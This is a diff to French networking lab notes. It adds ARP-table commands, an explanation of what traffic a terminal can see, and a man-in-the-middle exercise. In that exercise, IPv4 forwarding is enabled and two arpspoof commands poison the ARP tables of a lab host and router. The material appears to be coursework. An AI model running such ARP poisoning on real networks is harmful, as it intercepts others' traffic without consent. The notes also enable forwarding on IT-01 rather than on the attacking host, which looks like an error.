@@ -82,7 +82,30 @@ show ip nat translations
 pour creer une route par default une fois que le dhcp est configurer 
 ip route 0.0.0.0 0.0.0.0 dhcp   
 
-Affichez et analysez les tables arp de IT-01, RED-01 et de RT-01.
-```arp -n```
+### Affichez et analysez les tables arp de IT-01, RED-01 et de RT-01.  
+arp -a
+
+# Sur RED-01
+arp -a
+
+# Sur RT-01 (selon le type de routeur, la commande peut différer)
+show ip arp
+
+### 3) Dans un fonctionnement standard, quel trafic peut être intercepté par un terminal ?   
+
+Dans un réseau normal, un terminal ne peut intercepter que le trafic qui lui est destiné, ou le trafic de diffusion (broadcast) dans le réseau local. Cependant, avec des techniques de type "man-in-the-middle" (MITM) comme l'empoisonnement ARP, un terminal peut tromper d'autres machines pour intercepter le trafic non destiné.
+
+### 4) Activez l’IPv4 forwarding sur IT-01.   
+L'activation du forwarding IPv4 sur IT-01 permet au trafic de passer par IT-01 vers une autre destination. Voici la commande pour l’activer sur un système Linux :
+echo 1 > /proc/sys/net/ipv4/ip_forward
+
+### 5) Utilisez arpspoof sur RED-01 pour intercepter le trafic entre IT-01 et RT-01.   
+Sur RED-01, exécutez arpspoof pour empoisonner la table ARP de IT-01 et du routeur RT-01 afin qu'ils croient tous deux que RED-01 est la passerelle.
+
+# Empoisonnement ARP pour tromper IT-01 (en faisant croire que RED-01 est RT-01)
+arpspoof -i eth0 -t 10.1.0.1 10.1.0.254
+
+# Empoisonnement ARP pour tromper RT-01 (en faisant croire que RED-01 est IT-01)
+arpspoof -i eth0 -t 10.1.0.254 10.1.0.1
 
 
